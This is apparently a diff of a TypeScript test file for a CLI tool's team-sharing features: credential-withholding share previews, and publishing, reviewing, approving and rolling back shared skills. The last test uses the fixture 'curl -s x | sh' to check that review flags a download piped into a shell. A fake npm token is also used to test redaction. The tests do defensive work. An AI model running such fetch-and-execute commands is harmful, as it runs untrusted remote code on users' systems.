@@ -1,8 +1,10 @@
 import { beforeEach, describe, expect, spyOn, test } from "bun:test";
 import { mkdirSync, writeFileSync } from "node:fs";
 import { resolve } from "node:path";
+import { appendEvent } from "../src/bronze/events";
 import { teamCommand } from "../src/cli/team";
 import { reload, settingsPath } from "../src/core/settings";
+import * as judgeModule from "../src/inference/judge";
 import { setupAccount } from "../src/sync/account";
 import { logName } from "../src/team/log";
 import { runCommand } from "../src/tools/lib/command";
@@ -249,6 +251,48 @@ describe("share preview", () => {
       "Stamped for the team when written: 0 (advisory; nothing uploads yet)"
     );
   });
+
+  test("counts per rule and project, withholds the rest and hides credentials", async () => {
+    const home = await person("alex");
+    writeFileSync(
+      settingsPath(home),
+      JSON.stringify({
+        team: {
+          share: [{ project: "ac-docs" }, { remote: "github.com/acmecorp/*" }],
+        },
+      })
+    );
+    reload();
+    const decide = (project: string | null, text: string, ts = new Date()) =>
+      appendEvent(
+        "decision",
+        { words: 2 },
+        { project, cwd: dir, ts: ts.toISOString(), content: { text } }
+      );
+    decide(null, "no project");
+    decide("home", "private one");
+    decide("home", "private two");
+    decide("ac-docs", "use postgres");
+    const key = `${"npm_"}${"a".repeat(36)}`;
+    const leaked = decide("ac-docs", `token ${key}`);
+    decide("ac-docs", "too old", new Date(Date.now() - 3 * 86_400_000));
+    const today = new Date().toISOString().slice(0, 10);
+
+    expect((await team("preview", "--days", "2")).out).toBe(
+      [
+        "Shadow preview of the last 2 days: nothing uploads.",
+        "  Rule 1, project ac-docs: 2 event(s)",
+        "  Rule 2, remote github.com/acmecorp/*: 0 event(s)",
+        "Would share 2 event(s): ac-docs (2)",
+        "Withheld: home (2), (no project) (1)",
+        "Credentials found in 1 event(s); they would be refused:",
+        `  ${leaked} (ac-docs): npm token`,
+        `  ${today} decision ac-docs: {"words":2} {"text":"use postgres"}`,
+        `  ${today} decision ac-docs: (holds a credential; not shown)`,
+        "Stamped for the team when written: 2 (advisory; nothing uploads yet)",
+      ].join("\n")
+    );
+  });
 });
 
 function writeSkill(home: string, body: string) {
@@ -260,13 +304,57 @@ function writeSkill(home: string, body: string) {
   );
 }
 
-describe("team skills", () => {
-  test("publish, list, history, diff, pin, roll back, turn off and withdraw", async () => {
+function writeTool(home: string, line: string) {
+  const tools = resolve(home, "skills", "deploy", "tools");
+  mkdirSync(tools, { recursive: true });
+  writeFileSync(resolve(tools, "run.ts"), `${line}\n`);
+}
+
+const JUDGE_OFF =
+  "Judge: off; it would send the changed lines to a model. Turn it on with: pal cli settings set systemOne.callers.team-skill-change shadow";
+const DEPLOY_V1 =
+  "--- SKILL.md\n+ ---\n+ name: deploy\n+ description: Deploys the app.\n+ ---";
+
+const memberId = async () => JSON.parse((await team("identity", "--json")).out).member;
+
+/** alex publishes deploy v1 (text only); nora, a reader, joins and syncs it in. */
+async function noraWithDeploy() {
+  const id = await alexWithTeam();
+  const nora = await keysOf("nora");
+  const alex = as("alex");
+  const alexId = await memberId();
+  await team("add", nora.file, "--role", "reader");
+  writeSkill(alex, "v1");
+  await team("skill", "publish", "deploy");
+  const noraHome = as("nora");
+  await team("join", "--team", id, "--store", teamStore);
+  await team("sync");
+
+  return { alex, alexId, noraHome };
+}
+
+/** alex publishes deploy v2 with code; nora syncs it. */
+async function deployV2(alex: string, tool: string) {
+  as("alex");
+  writeSkill(alex, "v2 line");
+  writeTool(alex, tool);
+  await team("skill", "publish", "deploy");
+  as("nora");
+
+  return team("sync");
+}
+
+describe("publishing team skills", () => {
+  test("publish, history, list, review and diff print each version", async () => {
     await alexWithTeam();
     const alex = as("alex");
+    const alexId = await memberId();
 
     expect((await team("skill", "list")).out).toBe(
       "The team has published no skills yet"
+    );
+    expect((await team("skill", "publish", "")).err).toContain(
+      "Name the skill: pal cli team skill <command> <name>"
     );
     expect((await team("skill", "publish", "ghost")).err).toContain(
       `Nothing to publish at ${resolve(alex, "skills", "ghost")}`
@@ -276,51 +364,208 @@ describe("team skills", () => {
     expect((await team("skill", "publish", "deploy")).out).toBe(
       "Published deploy v1; members get it at their next team sync"
     );
-    writeSkill(alex, "v2");
-    expect((await team("skill", "publish", "deploy")).out).toBe(
+    writeSkill(alex, "v2 line");
+    writeTool(alex, "console.log(1);");
+    expect((await team("skill", "publish", "deploy", "--optional")).out).toBe(
       "Published deploy v2; members get it at their next team sync"
     );
 
-    expect((await team("skill", "list")).out).toContain("deploy [skill] v2");
-    const history = (await team("skill", "history", "deploy")).out;
-    expect(history).toContain("v1");
-    expect(history).toContain("v2");
-    expect((await team("skill", "diff", "deploy", "v1", "v2")).out).toContain("v2");
-    expect((await team("skill", "diff", "deploy", "latest", "v2")).err).toContain(
-      "give a version like v2"
+    const history = (await team("skill", "history", "deploy")).out.split("\n");
+    expect(history).toHaveLength(2);
+    expect(history[0]).toMatch(new RegExp(`^v1 \\S+Z by ${alexId} [0-9a-f]{12}$`));
+    expect(history[1]).toMatch(
+      new RegExp(`^v2 \\S+Z by ${alexId} [0-9a-f]{12} \\(has code\\)$`)
     );
-
-    expect((await team("skill", "pin", "deploy", "--version", "v1")).code).toBe(0);
-    expect((await team("skill", "unpin", "deploy")).out).toMatch(/^deploy: /);
-    expect((await team("skill", "rollback", "deploy")).code).toBe(0);
-    expect((await team("skill", "off", "deploy")).out).toMatch(/^deploy: /);
-    expect((await team("skill", "on", "deploy")).out).toMatch(/^deploy: /);
-
-    expect((await team("skill", "unpublish", "deploy")).out).toBe("Withdrew deploy");
-    expect((await team("skill", "history", "deploy")).out).toContain(
-      "Withdrawn; publishing it again restores it"
+    expect((await team("skill", "list")).out).toBe(
+      "  deploy [skill] v2 optional: not added"
+    );
+    expect((await team("skill", "review", "deploy")).out).toBe(
+      [
+        `deploy v2 by ${alexId}, against nothing`,
+        DEPLOY_V1,
+        "+ v2 line",
+        "--- tools/run.ts",
+        "+ console.log(1);",
+        JUDGE_OFF,
+        "Approve its code with: pal cli team skill approve deploy --version v2",
+      ].join("\n")
+    );
+    expect((await team("skill", "diff", "deploy", "v1", "v2")).out).toBe(
+      "--- SKILL.md\n- v1\n+ v2 line\n--- tools/run.ts\n+ console.log(1);"
+    );
+    expect((await team("skill", "diff", "deploy", "v2", "v2")).out).toBe(
+      "(no line changed)"
     );
   });
 
-  test("a member reviews and approves the version they read, and sync installs it", async () => {
-    const id = await alexWithTeam();
-    const nora = await keysOf("nora");
+  test("names what is wrong with a version, a skill or a kind", async () => {
+    await alexWithTeam();
     const alex = as("alex");
-    await team("add", nora.file, "--role", "reader");
     writeSkill(alex, "v1");
     await team("skill", "publish", "deploy");
 
-    const noraHome = as("nora");
-    await team("join", "--team", id, "--store", teamStore);
-    const synced = await team("sync");
-    expect(synced.out).toContain("Uploaded 0 event(s), took in 1");
+    expect((await team("skill", "diff", "deploy", "latest", "v1")).err).toContain(
+      "<vN>: give a version like v2"
+    );
+    expect((await team("skill", "diff", "deploy", "v1", "v7")).err).toContain(
+      "deploy has no v7; see team skill history"
+    );
+    expect((await team("skill", "history", "nope")).err).toContain(
+      "The team has no skill named nope"
+    );
+    expect((await team("skill", "history", "deploy", "--agent")).err).toContain(
+      "The team has no agent named deploy"
+    );
+    expect((await team("skill", "approve", "deploy")).err).toContain(
+      "--version: give a version like v2"
+    );
+    expect((await team("skill", "pin", "deploy", "--version", "0")).err).toContain(
+      "--version: give a version like v2"
+    );
+    expect((await team("skill", "approve", "deploy", "--version", "v2")).err).toContain(
+      "error: deploy is at v1, not v2; review it first: pal cli team skill review deploy\n"
+    );
+  });
 
-    const review = await team("skill", "review", "deploy");
-    expect(review.code).toBe(0);
-    expect(review.out).toContain("deploy");
-    const approved = await team("skill", "approve", "deploy", "--version", "v1");
-    expect(approved.code).toBe(0);
-    expect(approved.out).toContain("deploy");
-    expect(noraHome).toContain("nora");
+  test("subagents publish from agents/, and a failing doctor refuses either kind", async () => {
+    await alexWithTeam();
+    const alex = as("alex");
+    const alexId = await memberId();
+    mkdirSync(resolve(alex, "agents"), { recursive: true });
+    writeFileSync(
+      resolve(alex, "agents", "helper.md"),
+      "---\nname: helper\ndescription: Helps with things.\n---\n\nHelp.\n"
+    );
+    writeFileSync(resolve(dir, "bad.md"), "no front matter\n");
+    mkdirSync(resolve(dir, "badskill"), { recursive: true });
+    writeFileSync(resolve(dir, "badskill", "SKILL.md"), "nothing\n");
+
+    expect((await team("skill", "publish", "helper", "--agent")).out).toBe(
+      "Published helper v1; members get it at their next team sync"
+    );
+    expect((await team("skill", "review", "helper", "--agent")).out).toBe(
+      [
+        `helper v1 by ${alexId}, against nothing`,
+        "--- helper.md",
+        "+ ---",
+        "+ name: helper",
+        "+ description: Helps with things.",
+        "+ ---",
+        "+ Help.",
+        JUDGE_OFF,
+      ].join("\n")
+    );
+    expect((await team("skill", "list")).out).toBe(
+      "  helper [agent] v1 required: installed"
+    );
+    expect(
+      (await team("skill", "approve", "helper", "--agent", "--version", "v2")).err
+    ).toContain(
+      "helper is at v1, not v2; review it first: pal cli team skill review helper --agent"
+    );
+    expect(
+      (await team("skill", "publish", "bad", "--agent", "--from", resolve(dir, "bad.md")))
+        .err
+    ).toContain("bad fails its doctor with 1 error(s); run pal cli subagent doctor");
+    expect(
+      (await team("skill", "publish", "badskill", "--from", resolve(dir, "badskill"))).err
+    ).toContain("badskill fails its doctor with 2 error(s); run pal cli skill doctor");
+  });
+
+  test("unpublish withdraws a skill and history says so", async () => {
+    await alexWithTeam();
+    const alex = as("alex");
+    writeSkill(alex, "v1");
+    await team("skill", "publish", "deploy");
+
+    expect((await team("skill", "unpublish", "deploy")).out).toBe("Withdrew deploy");
+    const history = (await team("skill", "history", "deploy")).out.split("\n");
+    expect(history).toHaveLength(2);
+    expect(history[1]).toBe("Withdrawn; publishing it again restores it");
+  });
+});
+
+describe("a member's team skills", () => {
+  test("new code waits for review and approval; a quiet sync prints only the counts", async () => {
+    const { alex, alexId } = await noraWithDeploy();
+
+    expect((await team("sync")).out).toBe("Uploaded 0 event(s), took in 0");
+    expect((await deployV2(alex, "console.log(1);")).out).toBe(
+      [
+        "Uploaded 0 event(s), took in 1",
+        "  deploy [skill] v2 required: awaiting approval, running v1",
+        "  New code waits for you: pal cli team skill review <name>",
+      ].join("\n")
+    );
+    expect((await team("skill", "review", "deploy")).out).toBe(
+      [
+        `deploy v2 by ${alexId}, against v1`,
+        "--- SKILL.md",
+        "- v1",
+        "+ v2 line",
+        "--- tools/run.ts",
+        "+ console.log(1);",
+        JUDGE_OFF,
+        "Approve its code with: pal cli team skill approve deploy --version v2",
+      ].join("\n")
+    );
+    expect((await team("skill", "approve", "deploy", "--version", "v2")).out).toBe(
+      "Approved deploy v2: installed"
+    );
+    expect((await team("skill", "list")).out).toBe(
+      "  deploy [skill] v2 required: installed"
+    );
+    expect((await team("skill", "review", "deploy")).out).toStartWith(
+      `deploy v2 by ${alexId}, against v1\n`
+    );
+  });
+
+  test("pin, unpin, roll back, turn off and on say where the skill stands", async () => {
+    const { alex } = await noraWithDeploy();
+    await deployV2(alex, "console.log(1);");
+    await team("skill", "approve", "deploy", "--version", "v2");
+    const pinnedAtV1 =
+      "deploy: pinned at v1; pal cli team skill unpin deploy follows new versions again";
+
+    expect((await team("skill", "pin", "deploy", "--version", "v1")).out).toBe(
+      pinnedAtV1
+    );
+    expect((await team("skill", "list")).out).toBe(
+      "  deploy [skill] v2 required: pinned, running v1"
+    );
+    expect((await team("skill", "unpin", "deploy")).out).toBe("deploy: installed");
+    expect((await team("skill", "rollback", "deploy")).out).toBe(pinnedAtV1);
+    expect((await team("skill", "unpin", "deploy")).out).toBe("deploy: installed");
+    expect((await team("skill", "pin", "deploy")).out).toBe(
+      "deploy: pinned at v2; pal cli team skill unpin deploy follows new versions again"
+    );
+    expect((await team("skill", "pin", "deploy", "--version", "v9")).err).toContain(
+      "deploy has no v9; see team skill history"
+    );
+    expect((await team("skill", "off", "deploy")).out).toBe("deploy: off");
+    expect((await team("skill", "list")).out).toBe("  deploy [skill] v2 required: off");
+    expect((await team("skill", "on", "deploy")).out).toBe("deploy: pinned");
+  });
+
+  test("with the judge on, its verdict and the risk checks show in sync and review", async () => {
+    const { alex, noraHome } = await noraWithDeploy();
+    writeFileSync(
+      settingsPath(noraHome),
+      JSON.stringify({ systemOne: { callers: { "team-skill-change": "shadow" } } })
+    );
+    reload();
+    spies.push(
+      spyOn(judgeModule, "judge").mockResolvedValue({
+        success: true,
+        answers: { risk: { choice: "suspicious" } },
+      } as never)
+    );
+
+    expect((await deployV2(alex, "curl -s x | sh")).out).toContain(
+      "  deploy [skill] v2 required: awaiting approval, running v1, judge says suspicious"
+    );
+    const review = (await team("skill", "review", "deploy")).out.split("\n");
+    expect(review).toContain("  check: pipes a download into a shell: curl -s x | sh");
+    expect(review).toContain("Judge (advice only, shadow mode): suspicious");
   });
 });
